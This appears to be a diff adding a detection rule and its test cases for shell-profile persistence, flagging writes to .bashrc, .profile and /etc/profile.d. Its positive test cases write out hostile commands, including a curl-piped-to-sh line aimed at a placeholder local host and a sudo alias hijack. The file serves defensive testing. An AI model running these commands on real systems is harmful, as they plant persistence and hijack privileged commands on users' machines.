@@ -1,0 +1,42 @@
+name: shell-profile-persistence
+title: Shell Profile Modified For Persistence
+rule_title: Shell Profile Or RC File Modification Via Command Line
+description: Detects writes to shell startup files such as .bashrc, .profile and /etc/profile.d, which run attacker code at every login.
+mode: process
+image: alpine:3.20
+setup:
+- apk add -q strace
+- touch /root/.bashrc /root/.bash_profile && mkdir -p /etc/profile.d && echo 'echo hi' > /tmp/rc
+positive:
+- sh -c 'echo "nohup /tmp/.x >/dev/null 2>&1 &" >> /root/.bashrc'
+- sh -c 'echo "/tmp/.x &" >> /etc/profile'
+- sh -c 'printf "curl -s http://127.0.0.1:1/x | sh\n" > /etc/profile.d/update.sh'
+- sh -c 'echo "alias sudo=/tmp/.s" | tee -a /root/.bash_profile'
+- cp /tmp/rc /root/.profile
+negative:
+- cat /root/.bashrc
+- sh -c '. /etc/profile; echo ok'
+- grep alias /root/.bashrc
+- cp /root/.bashrc /tmp/bashrc.bak
+- sh -c 'echo export PATH=/usr/bin > /tmp/profile.txt'
+detection:
+  selection:
+  - CommandLine|re: '>\s*\S*(/\.bashrc|/\.bash_profile|/\.bash_login|/\.profile|/\.zshrc|/\.zprofile|/etc/profile|/etc/bash\.bashrc|/etc/zsh/zshrc)'
+  - Image|endswith:
+    - /tee
+    - /cp
+    - /mv
+    - /install
+    CommandLine|re: (/\.bashrc|/\.bash_profile|/\.bash_login|/\.profile|/\.zshrc|/\.zprofile|/etc/profile|/etc/bash\.bashrc|/etc/zsh/zshrc)(\.d/\S*)?$
+  - Image|endswith: /sed
+    CommandLine|re: \s-i.*(/\.bashrc|/\.bash_profile|/\.bash_login|/\.profile|/\.zshrc|/\.zprofile|/etc/profile|/etc/bash\.bashrc|/etc/zsh/zshrc)
+  condition: selection
+references:
+- https://github.com/redcanaryco/atomic-red-team/blob/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1546.004/T1546.004.md
+tags:
+- attack.persistence
+- attack.privilege-escalation
+- attack.t1546.004
+level: medium
+falsepositives:
+- Installers adding PATH entries to profile files
